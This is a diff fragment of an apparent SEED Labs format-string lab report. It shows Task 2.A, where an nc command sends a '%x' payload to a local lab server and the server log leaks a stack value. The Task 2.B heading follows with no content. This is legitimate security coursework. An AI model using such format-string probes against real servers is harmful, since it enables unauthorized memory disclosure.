@@ -100,3 +100,36 @@ server-10.9.0.5 | Received 1500 bytes.
 server-10.9.0.5 | Frame Pointer (inside myprintf):      0xffffd2a8
 server-10.9.0.5 | The target variable's value (before): 0x11223344
 ```
+
+## Task 2 - Printing Out the Server Program's Memory
+
+### Task 2.A - Stack Data
+
+Client side:
+
+```bash
+[10/22/25]seed@VM:~/.../attack-code$ echo "input -> %x" | nc 10.9.0.5 9090
+```
+
+Server Side:
+
+```bash
+server-10.9.0.5 | Got a connection from 10.9.0.1
+server-10.9.0.5 | Starting format
+server-10.9.0.5 | The input buffer's address:    0xffffd480
+server-10.9.0.5 | The secret message's address:  0x080b4008
+server-10.9.0.5 | The target variable's address: 0x080e5068
+server-10.9.0.5 | Waiting for user input ......
+server-10.9.0.5 | Received 31 bytes.
+server-10.9.0.5 | Frame Pointer (inside myprintf):      0xffffd3a8
+server-10.9.0.5 | The target variable's value (before): 0x11223344
+server-10.9.0.5 | input -> 11223344
+server-10.9.0.5 | The target variable's value (after):  0x11223344
+server-10.9.0.5 | (^_^)(^_^)  Returned properly (^_^)(^_^)
+```
+
+Only 1 `%x` is necessary to print 4 bytes.
+
+### Task 2.B - Heap Data
+
+
